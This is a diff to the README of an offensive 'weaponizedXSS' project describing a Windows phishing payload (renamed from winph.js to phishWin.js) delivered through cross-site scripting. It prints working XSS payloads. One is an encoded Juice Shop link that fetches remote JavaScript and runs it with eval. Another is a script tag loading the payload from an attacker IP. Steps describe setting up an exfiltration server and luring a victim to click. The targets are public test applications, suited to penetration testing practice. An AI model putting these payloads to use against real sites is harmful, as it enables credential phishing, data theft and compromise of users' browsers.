@@ -8,7 +8,7 @@ Typical use case scenarios:
 * internal network perspective (LAN)
   * Windows Active Directory environments (**NOTE**: no web application requirements)
 
-The payload (`winph.js`) supports the following options:
+The payload (`phishWin.js`) supports the following options:
 
 * no CSP bypass - issue AJAX request (i.e. perform client-side redirect for data exfiltration)
 
@@ -38,7 +38,7 @@ The payload (`winph.js`) supports the following options:
 
 * *(live example - OWASP Juice Shop - DOM XSS)*
 
-    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch(%27%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2FWindowsPhishing%2FwinphLiveExample.js%27).then(r%3D%3Er.text().then(t%3D%3Eeval(t)))%3B%22%3E
+    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch(%27%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2FWindowsPhishing%2FphishWinLiveExample.js%27).then(r%3D%3Er.text().then(t%3D%3Eeval(t)))%3B%22%3E
 
 ## Test Environment
 
@@ -54,7 +54,7 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
 
 ## Exploitation Steps
 
-1. [setup exploit] change payload variable values (`winph.js`; `redir.php`)
+1. [setup exploit] change payload variable values (`phishWin.js`; `redir.php`)
 
     `attVpsPath` - exfiltration web server base URI with path (i.e. scheme + FQDN + port + path; use trailing slash)
 
@@ -68,13 +68,12 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
 
     `url` - exfiltration web server URL
 
-attWsPhishPath
 2. [setup exploit] setup web server (to serve the payload/redirector)
 
 3. [social engineering attack] victim user clicks link
 
     ```
-    http://testphp.vulnweb.com/listproducts.php?cat=<script src=http://192.168.5.5/winph.js></script>
+    http://testphp.vulnweb.com/listproducts.php?cat=<script src=http://192.168.5.5/phishWin.js></script>
     ```
 
     * **NOTES**:
